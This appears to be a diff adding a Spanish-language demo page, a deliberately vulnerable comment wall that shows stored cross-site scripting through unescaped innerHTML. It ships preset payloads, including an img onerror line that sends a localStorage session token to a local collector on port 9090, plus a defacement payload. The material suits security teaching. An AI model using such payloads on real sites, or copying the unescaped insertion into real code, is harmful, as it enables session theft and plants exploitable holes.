@@ -1,0 +1,64 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<title>Muro, versión vulnerable</title>
+<style>
+  body { font-family: system-ui, sans-serif; max-width: 700px; margin: 24px auto; padding: 0 12px; }
+  textarea { width: 100%; font-family: monospace; }
+  .c { border: 1px solid #ccc; border-radius: 8px; padding: 8px 12px; margin: 8px 0; }
+  button { margin: 4px 4px 4px 0; }
+  .et { color: #c0392b; font-weight: bold; }
+</style>
+</head>
+<body>
+<h1>Muro, versión <span class="et">vulnerable</span></h1>
+<p>Esta página inserta los comentarios con <code>innerHTML</code>. Ahí está el fallo.</p>
+
+<textarea id="txt" rows="3" placeholder="Escribe un comentario…"></textarea><br>
+<button onclick="preset(0)">Payload: robar hacia el atacante</button>
+<button onclick="preset(1)">Payload: desfigurar</button>
+<button onclick="publicar()">Publicar</button>
+
+<div id="muro"></div>
+
+<script>
+  // Token ficticio para esta página de prueba. Solo se crea si no existe uno, para no
+  // reemplazar la sesión iniciada en el sitio principal.
+  if (!localStorage.getItem('token')) localStorage.setItem('token', 'sesion-admin-abc123');
+
+  const PAYLOADS = [
+    // Lee el token y lo envía al servidor del atacante (9090) mediante una petición de imagen.
+    `<img src=x onerror="new Image().src='http://localhost:9090/recolectar?token='+encodeURIComponent(localStorage.getItem('token'))+'&origen='+encodeURIComponent(location.href)">`,
+    `<img src=x onerror="document.body.style.background='crimson'">`
+  ];
+  const txt = document.getElementById('txt');
+  function preset(i) { txt.value = PAYLOADS[i]; }
+
+  async function publicar() {
+    await fetch('/api/publicaciones', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ autor: 'atacante', contenido: txt.value })
+    });
+    txt.value = '';
+    cargar();
+  }
+
+  async function cargar() {
+    const lista = await (await fetch('/api/publicaciones/vulnerable')).json();
+    const muro = document.getElementById('muro');
+    muro.innerHTML = '';
+    for (const p of lista) {
+      const d = document.createElement('div');
+      d.className = 'c';
+      // Vulnerabilidad: XSS almacenado. El contenido se inserta con innerHTML sin escapar,
+      // por lo que el navegador lo interpreta como HTML y ejecuta el script.
+      d.innerHTML = '<b>' + p.autor + ':</b> ' + p.contenido;
+      muro.appendChild(d);
+    }
+  }
+  cargar();
+</script>
+</body>
+</html>
